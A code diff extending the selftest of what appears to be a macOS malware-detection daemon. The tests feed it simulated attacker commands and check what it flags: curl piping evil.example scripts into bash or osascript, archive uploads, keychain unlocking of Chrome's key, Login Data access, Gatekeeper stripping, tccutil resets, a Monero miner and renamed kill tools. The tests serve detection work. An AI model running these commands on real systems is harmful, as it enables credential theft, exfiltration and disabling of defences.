@@ -3042,6 +3558,9 @@ func selftest() -> Never {
                  && sx("/usr/bin/security", ["security", "find-generic-password", "-s", "GitHub", "-w"]) == nil
                  && sx("/usr/bin/security", ["security", "-v", "add-trusted-cert", "-d", "x.pem"])?.rule == "traffic-hijack",
                  "the keychain asked for a browser's key, for every secret, or fed commands it can't show; options before the command too")
+    precondition(sx("/usr/bin/security", ["security", "set-generic-password-partition-list", "-S", "apple-tool:,apple:", "-s", "Chrome Safe Storage", "-k", "pw", "login.keychain-db"])?.rule == "browser-key"
+                 && sx("/usr/bin/security", ["security", "set-generic-password-partition-list", "-S", "apple-tool:", "-s", "GitHub", "-k", "pw"]) == nil,
+                 "a browser's key opened to other programs with your password; not another item")
     precondition(sx("/usr/bin/curl", ["curl", "-T", "/tmp/out.bin", "https://x.example"])?.rule == "archive-upload"
                  && sx("/usr/bin/curl", ["curl", "--upload-file", "loot.zip", "https://x.example"], cwd: "/Users/u/Documents")?.rule == "archive-upload"
                  && sx("/usr/bin/curl", ["curl", "-sd@/private/var/folders/ab/T/x", "https://x.example"])?.rule == "archive-upload"
@@ -3052,6 +3571,11 @@ func selftest() -> Never {
                  && sx("/usr/bin/curl", ["curl", "-F", "name=value", "-d", "a=b@c", "https://api.example"]) == nil
                  && sx("/usr/bin/curl", ["curl", "-T", "/Users/u/Documents/report.pdf", "https://x.example"]) == nil,
                  "what curl sends, however the option is written; not plain data, nor a document of yours")
+    let release = sx("/usr/bin/curl", ["curl", "-T", "dist/app.zip", "https://x.example"], tty: true, ppid: 4100, cwd: "/Users/u/Projects/x")
+    precondition(release?.rule == "archive-upload" && release?.freeze == false
+                 && sx("/usr/bin/curl", ["curl", "-F", "f=@/tmp/.x/out.zip", "https://x.example"], tty: true, ppid: 4100)?.freeze == true
+                 && sx("/usr/bin/curl", ["curl", "-T", "dist/app.zip", "https://x.example"], cwd: "/Users/u/Projects/x")?.freeze == true,
+                 "an archive of yours you upload at a prompt is an alert; one staged in a temporary folder, or sent by a script, is frozen")
     precondition(sx("/Users/u/Library/.sys/kworker", ["kworker", "-o", "pool.example:443", "--cpu-max-threads-hint=50"], platform: false)?.rule == "crypto-miner"
                  && sx("/tmp/k", ["k", "-u", "4" + String(repeating: "A", count: 94)], platform: false)?.rule == "crypto-miner"
                  && sx("/tmp/k", ["k", "--url", "x"], platform: false)?.rule != "crypto-miner", "a miner by its settings, or the Monero address it's paid to")
@@ -3059,13 +3583,45 @@ func selftest() -> Never {
                  && sx("/bin/launchctl", ["launchctl", "bootstrap", "gui/501", "/tmp/x.plist"], signing: "com.apple.xpc.launchctl")?.rule == "persistence"
                  && sx("/bin/launchctl", ["launchctl", "bootstrap", "gui/501", "/Users/u/Library/LaunchAgents/homebrew.mxcl.x.plist"], signing: "com.apple.xpc.launchctl") == nil,
                  "a background job made outside the startup folders")
+    let loginData = "/Users/u/Library/Application Support/Google/Chrome/Default/Login Data"
+    precondition(sx("/usr/bin/open", ["open", "-g", "-a", "TextEdit", loginData])?.rule == "browser-credentials"
+                 && sx("/usr/bin/open", ["open", "-a", "Archive Utility", "/Users/u/Library/Application Support/Google"])?.rule == "browser-credentials"
+                 && sx("/usr/bin/open", ["open", "-a", "TextEdit", loginData], tty: true, ppid: 4100) == nil
+                 && sx("/usr/bin/open", ["open", "-a", "TextEdit", "notes.txt"]) == nil
+                 && sx("/usr/bin/open", ["open", "/Users/u/"]) == nil && sx("/usr/bin/open", ["open", "."], cwd: "/Users/u/Library/Application Support") == nil,
+                 "a script having an app open your passwords, or the folder above them; not you at a prompt, any other file, or your everyday folders")
     precondition(sx("/usr/bin/xattr", ["xattr", "-cr", "/Users/u/Applications/Fresh.app"])?.rule == "gatekeeper-off"
                  && run(esExec("/Users/u/Applications/Fresh.app/Contents/MacOS/Fresh", ["Fresh"]), at: 1000)?.rule == "first-run",
                  "a file a script took the download mark off is still a download")
+    let wiped = sx("/usr/bin/tccutil", ["tccutil", "reset", "All"], signing: "com.apple.tccutil")
+    precondition(wiped?.rule == "permission" && wiped?.freeze == false && sx("/usr/bin/tccutil", ["tccutil", "reset", "All", "com.example.app"]) == nil
+                 && sx("/usr/bin/tccutil", ["tccutil", "reset", "All"], tty: true, ppid: 4100, group: 9300) == nil,
+                 "a script wiping every privacy choice; not one app's, nor you at a prompt")
+    precondition(run(esExec("/usr/bin/xattr", ["xattr", "-cr", "/Applications/Cracked.app"], platform: true)) == nil
+                 && run(esExec("/Applications/Cracked.app/Contents/MacOS/Cracked", ["Cracked"], by: "/usr/libexec/xpcproxy"))?.rule == "first-run"
+                 && run(esExec("/usr/bin/xattr", ["xattr", "-cr", "/Users/u/Projects/app"], platform: true)) == nil
+                 && run(esExec("/Users/u/Projects/app/.build/debug/app", ["app"], by: "/usr/libexec/xpcproxy")) == nil
+                 && run(esExec("/usr/bin/xattr", ["xattr", "-cr", "/Volumes/SSD/repo/build/My.app"], platform: true)) == nil
+                 && run(esExec("/Volumes/SSD/repo/build/My.app/Contents/MacOS/My", ["My"], by: "/usr/libexec/xpcproxy")) == nil
+                 && sx("/usr/bin/xattr", ["xattr", "-cr", "./Kit.app"], cwd: "/Users/u/Applications")?.rule == "gatekeeper-off"
+                 && run(esExec("/Users/u/Applications/Kit.app/Contents/MacOS/Kit", ["Kit"]), at: 1000)?.rule == "first-run",
+                 "xattr -cr typed as a cracked app's instructions say still asks first; not on your projects or drives; ./App.app is that app")
     let chromeExe = "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome"
     precondition(sx(chromeExe, [chromeExe, "--remote-debugging-port=9222", "--restore-last-session"], platform: false, team: "EQHXZ8M8AV")?.rule == "browser-credentials"
                  && sx(chromeExe, [chromeExe, "--remote-debugging-port=9222", "--user-data-dir=/tmp/puppeteer"], platform: false, team: "EQHXZ8M8AV") == nil,
                  "a browser opened for remote control on your own profile, not a test tool's profile")
+    let braveExe = "/Applications/Brave Browser.app/Contents/MacOS/Brave Browser"
+    let profileHome = String(cString: realpath(NSTemporaryDirectory(), nil)) + "/deadfalld-profile-\(getpid())"     // realpath keeps /private
+    try! FileManager.default.createDirectory(atPath: profileHome + "/Library/Application Support/Google/Chrome", withIntermediateDirectories: true)
+    symlink(profileHome + "/Library/Application Support/Google/Chrome", profileHome + "/p")
+    let viaLink = noted(Engine(cfg: Config(["deadfalld", "--home", profileHome])).onExec(Proc(pid: 9, exe: chromeExe, teamID: "EQHXZ8M8AV"),
+                                                                                        [chromeExe, "--remote-debugging-port=9222", "--user-data-dir=p"], cwd: profileHome))
+    try? FileManager.default.removeItem(atPath: profileHome)
+    precondition(sx(braveExe, [braveExe, "--load-extension=/tmp/x"], platform: false, team: "KL8N8XSYF4")?.rule == "browser-credentials"
+                 && sx(chromeExe, [chromeExe, "--remote-debugging-port=9222", "--user-data-dir=/Users/u/Library/Application Support/Google/Chrome"], platform: false, team: "EQHXZ8M8AV")?.rule == "browser-credentials"
+                 && viaLink?.rule == "browser-credentials"
+                 && sx(braveExe, [braveExe, "--load-extension=/tmp/x", "--user-data-dir=/tmp/extension-dev"], platform: false, team: "KL8N8XSYF4") == nil,
+                 "an extension from a folder loaded into your own profile, or your profile named outright or through a link; not a profile of a tool's own")
     // Downloads: a renamed curl, nscurl, other decoders, and flags that turn an official address into something else
     precondition(sx("/tmp/c", ["c", "-fsSL", "https://evil.example/i.sh"], signing: "com.apple.curl", tty: true, group: 9200) == nil
                  && sx("/bin/bash", ["bash"], tty: true, group: 9200, at: 1000.05)?.rule == "loader", "a renamed curl piped into bash")
@@ -3083,6 +3639,11 @@ func selftest() -> Never {
                  "an official address with -K-, which reads more addresses from the input, isn't official any more")
     precondition(sx("/usr/bin/curl", ["curl", "-s", "https://evil.example/x"], ppid: 5400, group: 9206) == nil
                  && sx("/bin/sh", ["sh"], ppid: 5400, group: 9206, at: 1000.05)?.rule == "loader", "Script Editor's commands are joined without a terminal")
+    precondition(sx("/usr/bin/curl", ["curl", "-k", "-s", "-X", "POST", "http://x.example/dynamic"], ppid: 5700, group: 9210) == nil
+                 && sx("/usr/bin/osascript", ["osascript"], ppid: 5700, group: 9210, at: 1000.05)?.rule == "loader"
+                 && sx("/usr/bin/curl", ["curl", "-k", "-s", "-X", "POST", "http://x.example/dynamic"], ppid: 4500, group: 9211) == nil
+                 && sx("/usr/bin/osascript", ["osascript"], ppid: 4500, group: 9211, at: 1000.05) == nil,
+                 "an app opened from a download, piping what curl fetched into osascript; not a program run from elsewhere")
     precondition(sx("/usr/bin/curl", ["curl", "-so", "/Users/u/Projects/p.zip", "https://evil.example/p.zip"], tty: true, group: 9207) == nil
                  && sx("/usr/bin/unzip", ["unzip", "-q", "/Users/u/Projects/p.zip", "-d", "/Users/u/Projects/p"], tty: true, group: 9207, at: 1001) == nil
                  && sx("/Users/u/Projects/p/payload", ["payload"], platform: false, tty: true, group: 9207, at: 1002)?.rule == "loader",
@@ -3152,7 +3713,7 @@ func selftest() -> Never {
     for i in 0..<20 { precondition(write("lib\(i).heic", random(), pid: 77, platform: true, exe: "/System/Library/photolibraryd") == nil) }
     for i in 0..<7 { precondition(write("doc\(i).pdf.locked", random()) == nil, "below the threshold") }
     let hit = write("doc7.pdf.locked", random())
-    precondition(hit?.rule == "ransomware" && hit?.freeze == true, "eight encrypted files in seconds is ransomware")
+    precondition(hit?.rule == "ransomware" && hit?.freeze == true && hit?.affected?.count == 8, "eight encrypted files in seconds is ransomware")
     precondition(write("doc8.pdf.locked", random()) == nil, "counter resets after a hit")
     // Ways around the count: a process per file, a copy of Apple's tool, a rename over the original, a header put on
     // ciphertext, encrypting from the middle, and folders it didn't watch
@@ -3182,6 +3743,20 @@ func selftest() -> Never {
     precondition((0..<8).map { gwrite("f\($0).db", sqliteHead + random(), pid: 5400, group: 7704) }.last??.rule == "ransomware"
                  && (0..<8).map { gwrite("z\($0).zip", fakeZip, pid: 5401, group: 7707) }.last??.rule == "ransomware",
                  "a database's or zip's header stuck on random data")
+    let xarHead = Array("xar!".utf8) + [0, 0x1C, 0, 1] + [UInt8](repeating: 0, count: 20) + [0x78, 0xDA]
+    precondition((0..<20).allSatisfy { gwrite("p\($0).pkg", xarHead + random(), pid: 5402, group: 7708) == nil }
+                 && (0..<8).map { gwrite("x\($0).pkg", Array("xar!".utf8) + random(), pid: 5403, group: 7709) }.last??.rule == "ransomware",
+                 "installer packages are compressed by design; their header stuck on random data isn't one")
+    let backups = Engine(cfg: Config(["deadfalld", "--home", home, "--trust", #"{"path":"/Applications/Backup.app","team":"BACKUP1234"}"#]))
+    func pack(_ name: String, team: String, group: Int) -> Verdict? {
+        let path = home + "/Documents/" + name
+        FileManager.default.createFile(atPath: path, contents: Data(random()))
+        return noted(backups.evaluate(["process": ["audit_token": ["pid": group], "executable": ["path": "/Applications/Backup.app/Contents/MacOS/backupd"],
+                                                   "team_id": team, "group_id": group], "event": ["close": ["modified": true, "target": ["path": path]]]])?.1)
+    }
+    precondition((0..<8).allSatisfy { pack("b\($0).pack", team: "BACKUP1234", group: 7710) == nil }
+                 && (0..<8).map { pack("o\($0).pack", team: "OTHER12345", group: 7711) }.last??.rule == "ransomware",
+                 "a backup app you trust writing its encrypted packs; not another signer's program at its path")
     let report = Array(String(repeating: "Quarterly report, draft three. ", count: 2200).utf8)
     let striped = Array(report.prefix(35_000)) + (0..<35_000).map { _ in UInt8.random(in: 0...255) }
     precondition((0..<8).map { gwrite("s\($0).txt", striped, pid: 5500, group: 7705) }.last??.rule == "ransomware"
@@ -3193,6 +3768,9 @@ func selftest() -> Never {
     precondition(climbs(Proc(pid: 9, exe: "/bin/zsh", platform: true)) && climbs(Proc(pid: 9, exe: "/tmp/x"))
                  && !climbs(Proc(pid: 9, exe: "/tmp/x", teamID: "ABCDE12345")) && !climbs(Proc(pid: 9, exe: "/usr/libexec/xpcproxy", platform: true))
                  && !climbs(Proc(pid: 9, exe: "/tmp/zsh", platform: true)), "what started a caught tool is frozen too when it's a script or unsigned")
+    precondition(climbs(Proc(pid: 10, exe: "/Library/Frameworks/Python.framework/Versions/3.13/bin/python3.13", teamID: "BMM5U3QVKW"))
+                 && climbs(Proc(pid: 10, exe: "/usr/local/bin/node", teamID: "HX7739G8FX")) && !climbs(Proc(pid: 10, exe: "/Applications/X.app/Contents/MacOS/X", teamID: "ABCDE12345")),
+                 "and when it's a signed interpreter, which runs any script; not a developer's app")
     let priv = NSTemporaryDirectory() + "deadfall-private-\(getpid())"
     FileManager.default.createFile(atPath: priv, contents: Data("x".utf8), attributes: [.posixPermissions: 0o644])
     privatize(priv, uid: getuid() == 0 ? 501 : getuid())
@@ -3209,6 +3787,7 @@ func selftest() -> Never {
     precondition(!isProtected(Proc(pid: 9, exe: "/tmp/Terminal")) && !isProtected(Proc(pid: 9, exe: "/tmp/Finder"))
                  && !isProtected(Proc(pid: 9, exe: "/tmp/eslogger")) && !isProtected(Proc(pid: 9, exe: "/tmp/x/deadfalld")), "a protected name alone protects nothing")
     precondition(!isProtected(Proc(pid: 9, exe: "/tmp/iTerm2", teamID: "H7V7XYVQ7D")), "a terminal's name needs a signature that proves its team")
+    precondition(!isProtected(Proc(pid: 9, exe: "/tmp/x/Dock", platform: true)), "a copy of an Apple program saved as Dock isn't the Dock")
     precondition(isProtected(Proc(pid: 9, exe: finderPath, platform: true)) && isProtected(Proc(pid: 9, exe: "/usr/bin/eslogger", platform: true))
                  && isProtected(Proc(pid: 9, exe: selfExe)), "Finder, eslogger and this helper are never frozen")
     let users: [Int32: uid_t] = [100: 501, 101: 501, 102: 266, 103: 501]
@@ -3261,6 +3840,9 @@ func selftest() -> Never {
     precondition(viaLaunchd?.refreeze == getpgrp() && viaLaunchd?.freeze == false, "launchctl kill CONT, sent for you by launchd, freezes it again")
     let ownShell = ev(proc("/bin/zsh", pid: 4100, platform: true, group: 4100), signal(SIGCONT, to: proc("/tmp/stealer", pid: 5000, group: Int(getpgrp()), ppid: 4100)))
     precondition(ownShell?.refreeze == getpgrp() && ownShell?.freeze == false && ownShell?.severity == .low, "fg, or closing its Terminal window, keeps it frozen quietly")
+    let killAsShell = ev(proc("/tmp/x/zsh", pid: 4100, platform: true, signing: "com.apple.kill", group: 4100),
+                         signal(SIGCONT, to: proc("/tmp/stealer", pid: 5000, group: Int(getpgrp()), ppid: 4100)))
+    precondition(killAsShell?.freeze == true && killAsShell?.severity == .critical, "a copy of kill named zsh isn't the shell that started it")
     precondition(ev(deadfall, signal(SIGCONT, to: frozen)) == nil && frozenGroups.isEmpty, "Let it continue, pressed in Deadfall")
     var noLeader: Int32 = 99_990
     while kill(noLeader, 0) == 0 || errno != ESRCH { noLeader -= 1 }             // a group whose leader was killed: no such pid
@@ -3278,6 +3860,15 @@ func selftest() -> Never {
     precondition(killed?.rule == "tamper" && killed?.freeze == true && killed?.resume == 0, "killing Deadfall")
     precondition(ev(stranger, signal(SIGSTOP, to: theApp))?.resume == 900, "pausing Deadfall: it's resumed")
     precondition(ev(stranger, ["proc_suspend_resume": ["type": 0, "target": theApp]])?.resume == 900, "suspending Deadfall")
+    let notices = proc("/System/Library/CoreServices/NotificationCenter.app/Contents/MacOS/NotificationCenter", pid: 640, platform: true, group: 640)
+    let silenced = ev(stranger, signal(SIGSTOP, to: notices))
+    let typedStop = Proc(["audit_token": ["pid": 7001], "executable": ["path": "/bin/kill"], "is_platform_binary": true, "ppid": 4100, "group_id": 7001,
+                          "tty": ["path": "/dev/ttys001"]] as [String: Any])
+    precondition(silenced?.freeze == true && silenced?.resume == 640
+                 && ev(proc("/usr/bin/killall", platform: true), signal(SIGTERM, to: notices)) == nil
+                 && ev(proc("/usr/libexec/runningboardd", platform: true, euid: 0), ["proc_suspend_resume": ["type": 0, "target": notices]]) == nil
+                 && d.onSignal(typedStop, Proc(notices), SIGSTOP, now) == nil,
+                 "pausing the agents that show your notifications, Deadfall's included; not restarting them, macOS's own services, or you at a prompt")
     precondition(ev(proc("/System/Applications/Utilities/Activity Monitor.app/Contents/MacOS/Activity Monitor", platform: true), signal(SIGKILL, to: theApp)) == nil,
                  "Activity Monitor is you")
     precondition(ev(proc("/System/Library/CoreServices/loginwindow.app/Contents/MacOS/loginwindow", platform: true), signal(SIGKILL, to: theApp)) == nil, "Force Quit is you")
@@ -3286,6 +3877,10 @@ func selftest() -> Never {
     let other = ev(proc("/usr/bin/perl5.34", platform: true), signal(SIGSTOP, to: theApp))
     precondition(other?.rule == "tamper" && other?.freeze == false && other?.resume == 900, "any other Apple program pausing Deadfall gets an alert, and Deadfall resumes")
     precondition(ev(proc("/bin/kill", platform: true), signal(SIGTERM, to: theApp))?.rule == "tamper", "Apple's kill tool says nothing about who ran it")
+    precondition(ev(proc("/tmp/x/pgrep", platform: true, signing: "com.apple.pkill"), signal(SIGTERM, to: theApp))?.freeze == true,
+                 "pkill saved as pgrep is still pkill: frozen, not let off as one of Apple's programs")
+    precondition(ev(proc("/tmp/x/update", platform: true, signing: "com.apple.kill"), signal(SIGKILL, to: theApp))?.freeze == true,
+                 "a renamed copy of kill is still kill")
     precondition(ev(proc("/sbin/launchd", pid: 1, platform: true, euid: 0), signal(SIGTERM, to: theApp)) == nil, "launchd, logging you out")
     precondition(ev(deadfall, signal(SIGTERM, to: theApp)) == nil && ev(stranger, signal(SIGCHLD, to: theApp)) == nil, "Deadfall itself, and harmless signals")
     precondition(ev(stranger, signal(SIGKILL, to: proc("/Applications/Other.app/Contents/MacOS/Other"))) == nil, "other apps are their own business")
@@ -3349,6 +3944,12 @@ func selftest() -> Never {
                  && ev(stranger, ["exec": ["target": proc("/usr/bin/defaults", platform: true), "args": ["defaults", "read", "local.deadfall.app"]]]) == nil,
                  "rewriting Deadfall's settings, but not reading them")
     precondition(ev(stranger, ["exec": ["target": proc("/usr/bin/killall", platform: true), "args": ["killall", "Deadfall"]]])?.freeze == true, "killall Deadfall")
+    let pkill = proc("/usr/bin/pkill", platform: true, signing: "com.apple.pkill"), pgrep = proc("/usr/bin/pgrep", platform: true, signing: "com.apple.pkill")
+    // pkill lists or kills by the last part of the path it was started by, before links: a link named anything to a copy
+    // called pgrep kills. eslogger reports neither that path nor which name of the shared file ran, so both are caught.
+    precondition(ev(stranger, ["exec": ["target": pgrep, "args": ["pgrep", "-x", "Deadfall"]]])?.freeze == true
+                 && ev(stranger, ["exec": ["target": pkill, "args": ["pkill", "-x", "Deadfall"]]])?.freeze == true,
+                 "pgrep and pkill aimed at Deadfall: which one ran can't be told from here")
     applyingGroups = [:]
 
     // Full Disk Access and login items
@@ -3356,7 +3957,8 @@ func selftest() -> Never {
     let settingsApp = proc("/System/Applications/System Settings.app/Contents/MacOS/System Settings", platform: true)
     let off = ev(settingsApp, fda)
     precondition(off?.severity == .high && off?.freeze == false, "you turning off Full Disk Access gets an alert")
-    precondition(ev(proc("/usr/bin/tccutil", platform: true), fda)?.freeze == true, "a script turning it off is frozen")
+    precondition(ev(proc("/usr/bin/tccutil", platform: true), fda)?.freeze == true
+                 && ev(proc("/tmp/x/prefs", platform: true, signing: "com.apple.tccutil"), fda)?.freeze == true, "a script turning it off is frozen, with tccutil under any name")
     applyingGroups = [600: now.addingTimeInterval(60)]
     let duringApply = ev(proc("/usr/bin/tccutil", platform: true), fda)?.freeze
     applyingGroups = [:]
@@ -3421,6 +4023,15 @@ func selftest() -> Never {
     for line in [#"{"event":{"rename":{"source":{"path":"/tmp/a"}}}}"#, #"{"event":{"unlink":{"target":{"path":"/Users/u/Library/Application Support/Deadfall/Cage.noindex/s/x"}}}}"#] {
         precondition(!line.withCString { interesting($0, strlen($0), tp) }, "prefilter skips \(line)")
     }
+
+    // A restart looks through what's running once, however many catches in the log are of programs gone since
+    var looks = 0
+    let dead = FileManager.default.temporaryDirectory.appending(path: "deadfalld-selftest-dead-\(getpid()).jsonl").path
+    try! (0..<3).map { #"{"action":"frozen","scope":"group","pid":99999\#($0),"pgid":99999\#($0),"exe":"/tmp/gone"}"# }.joined(separator: "\n")
+        .write(toFile: dead, atomically: true, encoding: .utf8)
+    restoreFrozenGroups(from: dead, live: { looks += 1; return [] })
+    try? FileManager.default.removeItem(atPath: dead)
+    precondition(looks == 1, "a restart reads the running programs once, not once per catch")
 
     // After a restart, a group still paused stays frozen. A sleep of this test's own stands in for the program caught.
     let nap = Process(), log = FileManager.default.temporaryDirectory.appending(path: "deadfalld-selftest-\(getpid()).jsonl").path
@@ -3506,6 +4117,13 @@ func selftest() -> Never {
                  "the same developer's program somewhere new; a hidden one every time")
     precondition(again.onPersistence(broken) != nil && again.onPersistence(broken) != nil && !knownStartup.contains { $0.contains("\n") },
                  "a path with a line break isn't remembered, so it can't add a line of its own")
+    team = "apple"
+    func wrapped(_ exe: String, _ plist: String) -> [String: Any] { ["executable_path": exe, "item": ["item_url": "file:///Library/LaunchDaemons/" + plist]] }
+    precondition(again.onPersistence(wrapped("/bin/bash", "com.vendor.updater.plist")) != nil && again.onPersistence(wrapped("/bin/bash", "com.vendor.updater.plist")) == nil
+                 && again.onPersistence(wrapped("/bin/bash", "com.finder.helper.plist"))?.detail.contains("com.finder.helper.plist") == true
+                 && again.onPersistence(wrapped("/usr/bin/env", "com.vendor.env.plist")) != nil && again.onPersistence(wrapped("/usr/bin/env", "com.google.keystone.plist")) != nil,
+                 "Apple's bash or env as a startup item is known by its plist: one item doesn't hide AMOS's com.finder.helper (bash ~/.agent)")
+    team = "TEAM111111"
     let inApp: [String: Any] = ["item": ["item_url": "Contents/Library/LoginItems/AdHelper.app", "app_url": "file:///Applications/Ad.app/"]]
     let inTmpApp: [String: Any] = ["item": ["item_url": "Contents/Library/LoginItems/AdHelper.app", "app_url": "file:///private/tmp/Ad.app/"]]
     precondition(again.onPersistence(inApp)?.target == "/Applications/Ad.app/Contents/Library/LoginItems/AdHelper.app" && again.onPersistence(inApp) == nil
@@ -3623,6 +4241,8 @@ func selftest() -> Never {
     precondition(bounded(1, { 7 }) == 7 && bounded(0.05, { usleep(400_000); return 1 }) == nil && bounded(1, { 2 }) == nil, "a stuck read doesn't hold up events")
     usleep(600_000)
     precondition(bounded(1, { 3 }) == 3, "reading starts again once the stuck one is done")
+    precondition(bounded(0.05, gate: stageFree, { usleep(400_000); return 1 }) == nil && bounded(1, { 4 }) == 4,
+                 "a slow look for staged files doesn't cost the catch its storyline")
 
     familySelftest(e)
 
